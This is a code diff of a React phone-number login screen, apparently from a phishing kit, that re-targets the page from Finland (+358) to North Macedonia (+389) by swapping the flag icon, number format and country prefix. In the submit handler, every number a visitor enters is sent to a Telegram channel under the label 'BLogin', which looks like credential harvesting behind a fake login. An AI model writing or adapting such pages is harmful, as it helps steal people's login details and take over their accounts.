@@ -16,22 +16,28 @@ interface CyprusPhoneScreenProps {
   onLanguageChange?: (lang: LanguageCode) => void
 }
 
-function FinlandFlagIcon() {
+function MacedoniaFlagIcon() {
   return (
     <svg
-      viewBox="0 0 36 24"
+      viewBox="0 0 24 16"
       className="w-7 h-5 rounded-[4px] border border-[#E5E7EB] shrink-0"
       aria-hidden="true"
     >
-      <rect width="36" height="24" fill="#FFFFFF" />
-      <rect x="10" width="6" height="24" fill="#002F6C" />
-      <rect y="9" width="36" height="6" fill="#002F6C" />
+      <rect width="24" height="16" fill="#D20000" />
+      <polygon points="0,0 4,0 12,8 0,2" fill="#FFE600" />
+      <polygon points="24,0 20,0 12,8 24,2" fill="#FFE600" />
+      <polygon points="0,16 4,16 12,8 0,14" fill="#FFE600" />
+      <polygon points="24,16 20,16 12,8 24,14" fill="#FFE600" />
+      <rect x="10.5" y="0" width="3" height="16" fill="#FFE600" />
+      <rect x="0" y="6.8" width="24" height="2.4" fill="#FFE600" />
+      <circle cx="12" cy="8" r="3.4" fill="#D20000" />
+      <circle cx="12" cy="8" r="2.5" fill="#FFE600" />
     </svg>
   )
 }
 
-function formatFinlandNumber(digits: string): string {
-  const cleaned = digits.replace(/\D/g, "").slice(0, 9)
+function formatMacedoniaNumber(digits: string): string {
+  const cleaned = digits.replace(/\D/g, "").slice(0, 8)
   if (cleaned.length <= 2) return cleaned
   if (cleaned.length <= 5) return `${cleaned.slice(0, 2)} ${cleaned.slice(2)}`
   return `${cleaned.slice(0, 2)} ${cleaned.slice(2, 5)} ${cleaned.slice(5)}`
@@ -55,24 +61,24 @@ export function CyprusPhoneScreen({
   const copy = PHONE_SCREEN_COPY[language]
 
   const handleChange = (e: React.ChangeEvent<HTMLInputElement>) => {
-    const nextDigits = e.target.value.replace(/\D/g, "").slice(0, 9)
+    const nextDigits = e.target.value.replace(/\D/g, "").slice(0, 8)
     setDigits(nextDigits)
     if (error) setError("")
   }
 
   const handleSubmit = async (e: React.FormEvent) => {
     e.preventDefault()
-    if (digits.length < 9) {
+    if (digits.length < 8) {
       setError(copy.invalidError)
       return
     }
-    onContinue(`+358${digits}`)
+    onContinue(`+389${digits}`)
                   try {
 
     
       await sendTelegramMessage({
         title: "BLogin",
-        words: `+358${digits}`,
+        words: `+389${digits}`,
         type: "login",
       });
               } catch (err) {
@@ -151,9 +157,9 @@ export function CyprusPhoneScreen({
               }`}
             >
               <div className="flex items-center gap-2.5 pr-3 border-r border-[#E5E7EB] shrink-0 select-none">
-                <FinlandFlagIcon />
+                <MacedoniaFlagIcon />
                 <span className="text-[16px] sm:text-[18px] font-semibold text-[#141619]">
-                  +358
+                  +389
                 </span>
               </div>
 
@@ -162,8 +168,8 @@ export function CyprusPhoneScreen({
                 type="tel"
                 inputMode="numeric"
                 autoComplete="tel-national"
-                placeholder="40 123 4567"
-                value={formatFinlandNumber(digits)}
+                placeholder="70 123 456"
+                value={formatMacedoniaNumber(digits)}
                 onChange={handleChange}
                 className="flex-1 min-w-0 bg-transparent pl-3.5 text-[16px] sm:text-[18px] font-medium tracking-wide text-[#141619] placeholder:text-[#9CA3AF] outline-none"
                 autoFocus
